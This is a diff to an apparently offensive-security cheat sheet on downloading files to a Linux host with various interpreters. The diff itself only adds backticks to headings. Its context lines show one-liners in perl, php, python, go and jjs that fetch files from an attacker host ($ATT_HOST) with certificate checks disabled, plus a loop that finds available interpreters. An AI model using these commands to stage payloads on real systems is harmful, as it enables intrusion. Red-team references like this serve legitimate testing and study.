@@ -19,7 +19,7 @@
 tools=("cpan" "go" "irb" "java" "javac" "jjs" "perl" "php*" "python2*" "python3*" "ruby*"); echo '[*] languages - file download - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done
 ```
 
-## cpan (HTTP; HTTPS)
+## `cpan` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/cpan](https://linux.die.net/man/1/cpan)
 
@@ -91,7 +91,7 @@ quit
 md5sum $PWD/$RFILE;
 ```
 
-## go (HTTP; HTTPS)
+## `go` (HTTP; HTTPS)
 
 [https://pkg.go.dev/cmd/go](https://pkg.go.dev/cmd/go)
 
@@ -164,7 +164,7 @@ echo "package main; import(\"os\"; \"io\"; \"net/http\"; \"crypto/tls\"); func m
 go run dl.go; md5sum $PWD/$RFILE;
 ```
 
-## irb (HTTP; HTTPS)
+## `irb` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/irb](https://linux.die.net/man/1/irb)
 
@@ -236,7 +236,7 @@ quit;
 md5sum $PWD/$RFILE;
 ```
 
-## java + javac (HTTP; HTTPS)
+## `java` + `javac` (HTTP; HTTPS)
 
 [https://docs.oracle.com/en/java/javase/17/docs/specs/man/java.html](https://docs.oracle.com/en/java/javase/17/docs/specs/man/java.html)
 
@@ -479,7 +479,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
 java HttpGetFileDownloadSelfSignedX509 $URL $RFILE; md5sum $PWD/$RFILE;
 ```
 
-## jjs (HTTP; HTTPS)
+## `jjs` (HTTP; HTTPS)
 
 [https://docs.oracle.com/en/java/javase/14/docs/specs/man/jjs.html](https://docs.oracle.com/en/java/javase/14/docs/specs/man/jjs.html)
 
@@ -529,7 +529,7 @@ echo "var URL=Java.type('java.net.URL'); var ws=new URL(\"$URL\"); var Channels=
 
 **TODO**
 
-## perl (HTTP; HTTPS)
+## `perl` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/perl](https://linux.die.net/man/1/perl)
 
@@ -595,7 +595,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
 perl -e 'use Env; use Env qw(URL RFILE); use LWP::UserAgent; $req=LWP::UserAgent->new; $req->ssl_opts(verify_hostname=>0); $req->ssl_opts(SSL_verify_mode=>0); $req->get($URL,":content_file"=>$RFILE);'; md5sum $PWD/$RFILE;
 ```
 
-## php (HTTP; HTTPS)
+## `php` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/php](https://linux.die.net/man/1/php)
 
@@ -661,7 +661,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
 php -r '$a=array("ssl"=>array("verify_peer"=>false,"verify_peer_name"=>false,),); $c=file_get_contents(getenv("URL"), false, stream_context_create($a)); file_put_contents(getenv("RFILE"), $c);'; md5sum $PWD/$RFILE;
 ```
 
-## python (HTTP; HTTPS)
+## `python` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/python](https://linux.die.net/man/1/python)
 
@@ -741,7 +741,7 @@ python2 -c 'from os import environ as e; from urllib import urlretrieve; import 
 python3 -c 'from os import environ as e; from urllib.request import urlretrieve; import ssl; ssl._create_default_https_context=ssl._create_unverified_context; urlretrieve(e["URL"], e["RFILE"])'; md5sum $PWD/$RFILE;
 ```
 
-## ruby (HTTP; HTTPS)
+## `ruby` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/ruby](https://linux.die.net/man/1/ruby)
 
